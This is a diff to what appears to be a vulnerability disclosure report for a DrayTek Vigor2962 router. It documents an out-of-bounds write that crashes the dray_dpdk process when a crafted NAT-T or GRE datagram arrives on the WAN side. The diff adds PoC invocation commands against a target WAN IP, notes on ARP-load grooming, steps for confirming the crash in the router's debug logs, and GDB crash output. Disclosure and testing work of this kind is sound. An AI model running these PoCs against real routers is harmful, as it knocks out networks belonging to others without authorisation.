@@ -98,35 +98,44 @@ without sending.
 
 **Crash confirmation (authoritative: Web Debug Logs).** The monitor auto-restarts
 `dray_dpdk`, so LAN may return or flap after a real crash; ping-only acceptance
-can misclassify. Authoritative records are generated through the DUT's Web admin
-UI (HTTPS; credentials supplied at test time; not attacker-facing):
+can misclassify. Authoritative records come from the DUT Web admin UI
+(`Diagnostics >> Debug Logs`), or the optional helper below; Web admin credentials
+are supplied at test time and are not attacker-facing.
 
-1. Wait 10–30 s after the trigger, or until the Web UI responds. WAN80 and Web may
-   stay up even when LAN is down.
-2. Open `Diagnostics >> Debug Logs`. Choose **Basic Logs** (includes
-   `errorDetectedTimeLog`, `current`, latest coredump) or **Full Logs** (all
-   coredumps + 10 s packet capture), click **Generate Log**, then **Download**.
-3. Check for a new `..._dpdk_dies_Process Die` record in `errorDetectedTimeLog`, a
-   new `[Monitor] dray_dpdk dies (Process Die). Restart dray_dpdk!` line in
-   `current`, and the crash core (`newest_CD.tar.gz`; SIGSEGV `PC=0x7af300`). Web
-   Syslog Explorer is a DrayOS event-syslog page and did not contain them; use
-   Debug Logs for crash-capture evidence (remote syslog is an event channel, not
-   a crash-log capture).
-4. Optional automation (standard library; no CLI/console):
+**One-command view (optional, easiest).** Wait 10–30 s after the trigger, then:
 
 ```bash
 export VIGOR_WEB_USER=admin VIGOR_WEB_PASSWORD='<WEB_ADMIN_PASSWORD>'
-python3 web_crash_log.py --target <TARGET_WAN_IP> --out /tmp/base.tar
-# note the printed Process Die count N; run the PoC; wait 10-30 s; then:
-python3 web_crash_log.py --target <TARGET_WAN_IP> --baseline-count N \
-    --out /tmp/after.tar
+python3 web_crash_log.py --target <TARGET_WAN_IP>
 ```
 
-With `--baseline-count`, exit 0 / `PASS` means a new Process Die record was
-captured; without it, compare the latest Process Die timestamp with this run
-(Basic Logs by default; `--mode full` collects all coredumps and the 10 s
-capture). Power-cycle only if Web/LAN/WAN management stays unreachable; logs
-persist and remain downloadable after recovery.
+It logs in over HTTPS, generates Basic Logs and prints the **latest**
+`dpdk_dies_Process Die` record and latest monitor line. Compare the printed
+timestamp with the trigger. The helper only automates the manual clicks below;
+if it fails, use the Web UI.
+
+**Manual Web UI (no script).**
+
+1. Open `https://<TARGET_WAN_IP>/` (or the DUT LAN Web IP) and log in as admin.
+2. `Diagnostics >> Debug Logs` → **Basic Logs** (includes `errorDetectedTimeLog`,
+   `current`, latest coredump) or **Full Logs** (all coredumps + 10 s capture) →
+   **Generate Log** → wait for `debug log ready` → **Download**
+   (`Vigor2962_*_dbglog.tar`).
+3. Extract and check for a record newer than the trigger:
+
+   ```bash
+   tar -xf Vigor2962_*_dbglog.tar
+   tr -d '\000' < errorDetectedTimeLog | grep 'dpdk_dies_Process Die' | tail -n 5
+   grep -a '\[Monitor\] dray_dpdk dies' current | tail -n 5
+   ```
+
+   New `..._dpdk_dies_Process Die` and/or `[Monitor] dray_dpdk dies (Process Die).
+   Restart dray_dpdk!` lines confirm the crash; `newest_CD.tar.gz` holds the core.
+   Syslog Explorer is an event-syslog page and does not contain these records.
+   Logs/core persist and can be downloaded via WAN80 even when LAN is down.
+
+Power-cycle only if Web/LAN/WAN management stays unreachable; logs persist and
+remain downloadable after recovery.
 
 The PoC's three post-trigger LAN pings (`--lan-probe-count`, default 3) are only
 a quick indicator: `CRASH INDICATOR` means LAN was down for those probes; it
@@ -141,6 +150,34 @@ Trimmed quick-indicator output (validation values replaced with placeholders):
 [*] LAN observer probes after trigger: 0/3 replies
 [+] CRASH INDICATOR (quick): LAN ping <DUT_LAN_IP> stopped replying after trigger (0/3 probes). The monitor may restart dray_dpdk and LAN may return; confirm via Web Diagnostics >> Debug Logs or a core. Power-cycle only if management stays down.
 ```
+
+**Example captured crash log (excerpt; the full log contains boot/older history
+and is much larger).** From one WAN-only OOB attempt captured via Web Debug Logs:
+
+```text
+$ tar -tf Vigor2962_*_dbglog.tar | head -n 6
+4.4.6.4_<build>_debug-info
+cmmDbg
+current
+errorDetectedTimeLog
+newest_CD.tar.gz
+topSnapshot
+$ tr -d '\000' < errorDetectedTimeLog | grep 'dpdk_dies_Process Die' | tail -n 3
+20261224_141645_00005821_00008862_dpdk_dies_Process Die
+20261224_143720_00005821_00008862_dpdk_dies_Process Die
+20261224_151100_00005821_00008862_dpdk_dies_Process Die   <- new after trigger
+$ grep -a '\[Monitor\] dray_dpdk dies' current | tail -n 1
+20261224_151100_00005821_00008862 [Monitor] dray_dpdk dies (Process Die). Restart dray_dpdk!
+$ # core from newest_CD.tar.gz / GDB (excerpt)
+Program terminated with signal SIGSEGV, Segmentation fault.
+#0  0x00000000007af300 in ?? ()
+pc             0x7af300
+x20            0x4444444444444444
+```
+
+Timestamps/PIDs above are one validation run; the new record after the trigger
+is the crash evidence. The full `errorDetectedTimeLog`/`current` are retained in
+the downloaded archive and in `artifacts/web-dbglog-single-oob.txt`.
 
 **Reproducibility and retry.** The OOB write itself is deterministic (GDB
 confirmation in §4.4), but turning it into a single-datagram crash requires an
@@ -176,7 +213,7 @@ from `poc/`; all accept `--print-only` and optional
 | `poc_gre_precise_oob.py` | GRE | Controlled precise OOB write | `sudo python3 poc_gre_precise_oob.py <TARGET_WAN_IP> --oob-len 64` |
 | `poc_natt_max_oob.py` | NAT-T | Max-length / wrap OOB modes | `sudo python3 poc_natt_max_oob.py <TARGET_WAN_IP> --mode maxlen` |
 | `poc_gre_max_oob.py` | GRE | Max-length / wrap OOB modes | `sudo python3 poc_gre_max_oob.py <TARGET_WAN_IP> --mode maxlen` |
-| `web_crash_log.py` | Web admin | Download Debug Logs and verify crash records | `python3 web_crash_log.py --target <TARGET_WAN_IP> --baseline-count N` |
+| `web_crash_log.py` | Web admin | Print latest dray_dpdk crash record from Debug Logs (optional) | `python3 web_crash_log.py --target <TARGET_WAN_IP>` |
 
 `--mode` accepts `maxlen` (L=65515), `maxctrl` (max write reach; default for
 crash) and `large`. Crash scripts default to ARP-load grooming; `--wan-load none`
@@ -379,18 +416,16 @@ use GDB for crash validation.
 1. Read the current DUT WAN IP (DHCP; re-check after reboot) and confirm firmware
    is 4.4.6.4 and the Web admin UI/HTTPS is reachable. Optionally start a LAN
    ping observer as a quick indicator; it sends ICMP only.
-2. Optional baseline: capture Web Debug Logs and note the Process Die count N
-   (`python3 poc/web_crash_log.py --target <TARGET_WAN_IP> --out /tmp/base.tar`).
-3. Run `sudo python3 poc/poc_natt_crash.py <TARGET_WAN_IP>` from the case directory
+2. Run `sudo python3 poc/poc_natt_crash.py <TARGET_WAN_IP>` from the case directory
    (see §3.1). The script starts the WAN ARP load, rotates RX, sends one
    `maxctrl` datagram, stops the load, and performs three quick LAN probes.
-4. Wait 10–30 s for the monitor to restart `dray_dpdk`; LAN may recover, flap, or
+3. Wait 10–30 s for the monitor to restart `dray_dpdk`; LAN may recover, flap, or
    stay down; WAN80/Web may stay reachable. Capture Web Debug Logs as in §3.1
-   (`Diagnostics >> Debug Logs`) and check for a new Process Die record/monitor
-   line/core; `web_crash_log.py --baseline-count N` returns `PASS` only on a new
-   Process Die record. This is the authoritative acceptance check; it works even
-   when LAN is down as long as the Web UI is reachable.
-5. If no new Process Die record: re-check the WAN IP, rerun, and power-cycle when
+   (`Diagnostics >> Debug Logs`, or `web_crash_log.py --target <TARGET_WAN_IP>`)
+   and check for a Process Die/monitor record newer than the trigger and the
+   crash core. This is the authoritative acceptance check; it works even when LAN
+   is down as long as the Web UI is reachable.
+4. If no new Process Die record: re-check the WAN IP, rerun, and power-cycle when
    management is unreachable or before a clean retry. If management stays down,
    power-cycle to recover; logs persist and can be downloaded after recovery.
    A cold boot may set RTC to 2000, which does not affect the result.
@@ -421,7 +456,7 @@ All artifacts are in `artifacts/`; GDB commands and core decompression are in
 | NAT-T single-datagram crash | `dray_dpdk-natt-single-crash.core.gz`, `gdb-natt-single-crash.txt` | `Process Die` 20261224_092800; PID 1462→3806; `PC=0x7af300`; `x20/x27=0x5a...` |
 | GRE single-datagram crash | `dray_dpdk-gre-single-crash.core.gz`, `gdb-gre-single-crash.txt` | `Process Die` 20261224_094748; PID 1462→13816; `PC=0x7af300`; `x20/x27=0x41...` |
 | WAN-only single-datagram crash | `dray_dpdk-wan-arp-single-crash.core.gz`, `gdb-wan-arp-single-crash.txt` | WAN ARP groom + one OOB: `Process Die` 20261224_151100; `PC=0x7af300`; `x20/x27=0x44...`; core captured via Web Debug Logs |
-| Web Debug Logs capture | `web-dbglog-single-oob.txt` | Basic Logs archive: new Process Die/monitor lines + newest core; Syslog Explorer is not a crash channel; helper baseline `PASS` 24→25 |
+| Web Debug Logs capture | `web-dbglog-single-oob.txt` | Basic Logs archive: new Process Die/monitor lines + newest core; Syslog Explorer is not a crash channel; optional helper prints latest record |
 | Crash log excerpt | `errorDetectedTimeLog-excerpt.txt` | 4.4.6.4 `dpdk_dies_Process Die` records |
 | WAN-only validation | `wan-only-validation.txt` | ARP-load NAT-T runs vs controls; plain IPv4/UDP and HTTP load results |
 | Third-party repro audit | `third-party-repro-audit.txt` | Fresh-clone README attempts, misses, later crash, transient ping event, coupling checklist, Web Debug Logs correction |
